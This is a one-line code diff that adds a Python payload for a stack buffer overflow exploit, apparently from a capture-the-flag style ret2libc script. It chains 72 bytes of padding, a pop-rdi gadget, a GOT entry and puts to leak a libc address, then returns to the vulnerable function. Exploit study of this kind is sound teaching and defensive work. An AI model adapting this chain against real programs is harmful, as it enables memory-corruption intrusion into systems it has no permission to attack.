@@ -1,0 +1,1 @@
+payload1 = flat([b'A'*72, pop_rdi, libc_start_main_got, puts_plt, vuln_func])
